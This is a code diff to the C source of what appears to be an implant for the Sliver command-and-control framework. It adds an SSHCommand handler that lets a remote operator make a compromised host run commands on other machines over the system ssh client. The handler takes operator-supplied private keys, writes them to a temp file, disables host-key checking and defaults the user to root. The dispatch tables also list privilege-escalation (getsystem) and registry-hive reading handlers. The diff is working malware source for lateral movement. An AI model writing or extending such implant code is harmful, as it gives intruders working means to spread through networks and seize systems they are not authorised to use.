@@ -1854,6 +1854,30 @@ static int handle_task(const sliver_envelope_t *req, sliver_buf_t *out) {
  * DLL export). Hosting the CLR inside the implant is the SLIVER_ENABLE_INPROC_CLR build
  * (W6), and this keeps the default artifact small enough for its budget.
  */
+
+/* Shared "usable temp directory" rule for the process-spawning handlers (payload files and
+ * SSH keys). Kept next to the handlers because it must not pull in <windows.h>.
+ */
+static int temp_dir(char *out, size_t cap) {
+  const char *base = NULL;
+#if defined(_WIN32)
+  base = getenv("TEMP");
+  if (base == NULL || base[0] == 0) {
+    base = getenv("TMP");
+  }
+#else
+  base = getenv("TMPDIR");
+#endif
+  if (base == NULL || base[0] == 0) {
+#if defined(_WIN32)
+    base = ".";
+#else
+    base = "/tmp";
+#endif
+  }
+  return snprintf(out, cap, "%s", base) < (int)cap ? 1 : 0;
+}
+
 static int write_temp_payload(const char *suffix, const void *data, size_t len, char *path,
                               size_t cap) {
   char dir[512];
@@ -2328,6 +2352,172 @@ static int handle_call_extension(const sliver_envelope_t *req, sliver_buf_t *out
 #endif
 }
 
+
+/* --- v0.22 W6: SSHCommand (86 -> 86) ------------------------------------
+ *
+ * The implant does not embed an SSH stack: it drives the system `ssh` (Windows 10+ ships one,
+ * POSIX always has one), which keeps the artifact small and behaves exactly like the
+ * operator's own client. A password cannot be fed to ssh non-interactively without
+ * `sshpass`, so that combination is refused with an explanation instead of hanging on a
+ * prompt; key material is written to a temp file and passed with -i.
+ */
+static int handle_ssh_command(const sliver_envelope_t *req, sliver_buf_t *out) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  char user[128];
+  char host[256];
+  char command[1024];
+  char password[256];
+  const unsigned char *key = NULL;
+  size_t key_len = 0;
+  uint32_t port = 22;
+  char target[420];
+  char key_path[512];
+  char dir[512];
+  char script[512];
+  const char *argv[16];
+  size_t argc = 0;
+  sliver_buf_t captured;
+  sliver_buf_t stderr_buf;
+  uint32_t pid = 0;
+  uint32_t status = 0;
+  int rc;
+
+  user[0] = 0;
+  host[0] = 0;
+  command[0] = 0;
+  password[0] = 0;
+  key_path[0] = 0;
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    uint64_t v = 0;
+    char *dst = NULL;
+    size_t cap = 0;
+    if (field == 6 && wire == 2) {
+      if (sliver_reader_bytes(&r, &key, &key_len) != 0) {
+        return sliver_empty_response_encode(out, "ssh: malformed PrivKey");
+      }
+      continue;
+    }
+    if (wire == 2) {
+      switch (field) {
+        case 1: dst = user; cap = sizeof(user); break;
+        case 2: dst = host; cap = sizeof(host); break;
+        case 4: dst = command; cap = sizeof(command); break;
+        case 5: dst = password; cap = sizeof(password); break;
+        default: break;
+      }
+    }
+    if (dst == NULL) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "ssh: malformed request");
+      }
+      continue;
+    }
+    {
+      size_t n = 0;
+      const uint8_t *bytes = NULL;
+      if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return sliver_empty_response_encode(out, "ssh: malformed request");
+      }
+      if (n >= cap) {
+        n = cap - 1;
+      }
+      memcpy(dst, bytes, n);
+      dst[n] = 0;
+    }
+    (void)v;
+    (void)port;
+  }
+  /* Port arrives as a varint, so it is read in a second, tiny pass over the same buffer:
+   * keeping one parser keeps the field handling in one place. */
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    uint64_t v = 0;
+    if (wire != 0) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        break;
+      }
+      continue;
+    }
+    if (sliver_reader_varint(&r, &v) != 0) {
+      break;
+    }
+    if (field == 3 && v > 0 && v < 65536) {
+      port = (uint32_t)v;
+    }
+  }
+  if (host[0] == 0 || command[0] == 0) {
+    return sliver_empty_response_encode(out, "ssh: Hostname and Command are required");
+  }
+  if (password[0] != 0 && key_len == 0) {
+    return sliver_empty_response_encode(
+        out, "ssh: password authentication needs sshpass, which this implant does not bundle; "
+             "use PrivKey instead");
+  }
+  if (!temp_dir(dir, sizeof(dir)) ||
+      snprintf(key_path, sizeof(key_path), "%s/sl-ssh-%u.key", dir, (unsigned)sliver_now_ms()) >=
+          (int)sizeof(key_path)) {
+    return sliver_empty_response_encode(out, "ssh: no usable temp directory");
+  }
+  if (key_len > 0) {
+    FILE *kf = fopen(key_path, "wb");
+    if (kf == NULL) {
+      return sliver_empty_response_encode(out, "ssh: cannot write the private key");
+    }
+    if (fwrite(key, 1, key_len, kf) != key_len) {
+      (void)fclose(kf);
+      (void)remove(key_path);
+      return sliver_empty_response_encode(out, "ssh: short write of the private key");
+    }
+    (void)fclose(kf);
+  }
+  (void)snprintf(target, sizeof(target), "%s%s%s", user[0] != 0 ? user : "root",
+                 user[0] != 0 ? "@" : "@", host);
+  (void)snprintf(script, sizeof(script), "%u", (unsigned)port);
+
+  argv[argc++] = "-o";
+  argv[argc++] = "StrictHostKeyChecking=no";
+  argv[argc++] = "-o";
+  argv[argc++] = "BatchMode=yes";
+  argv[argc++] = "-p";
+  argv[argc++] = script;
+  if (key_len > 0) {
+    argv[argc++] = "-i";
+    argv[argc++] = key_path;
+  }
+  argv[argc++] = target;
+  argv[argc++] = command;
+  argv[argc] = NULL;
+
+  sliver_buf_init(&captured);
+  sliver_buf_init(&stderr_buf);
+#if defined(_WIN32)
+  rc = sliver_proc_exec("ssh.exe", argv, argc, 1, &captured, &stderr_buf, &pid, &status, 0, NULL, 0);
+#else
+  rc = sliver_proc_exec("ssh", argv, argc, 1, &captured, &stderr_buf, &pid, &status, 0, NULL, 0);
+#endif
+  if (key_len > 0) {
+    (void)remove(key_path);
+  }
+  if (rc != 0) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return sliver_empty_response_encode(out, "ssh: could not start the ssh client");
+  }
+  LOG_DEBUG("rpc: ssh %s exit %u (%u/%u bytes)", target, (unsigned)status,
+            (unsigned)captured.len, (unsigned)stderr_buf.len);
+  if (captured.len > 0) {
+    (void)sliver_buf_put_string(out, 1, (const char *)captured.data);
+  }
+  if (stderr_buf.len > 0) {
+    (void)sliver_buf_put_string(out, 2, (const char *)stderr_buf.data);
+  }
+  sliver_buf_free(&captured);
+  sliver_buf_free(&stderr_buf);
+  return 0;
+}
+
 static const rpc_entry_t g_handlers[] = {
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
      * POSIX build answered no liveness probe at all (the server then declared the
@@ -2374,6 +2564,7 @@ static const rpc_entry_t g_handlers[] = {
      handle_register_extension},
     {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
     {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
+    {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
     {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
     {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ,
      handle_reg_read_hive},
@@ -2414,6 +2605,7 @@ static const rpc_entry_t g_handlers[] = {
      handle_register_extension},
     {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
     {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
+    {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
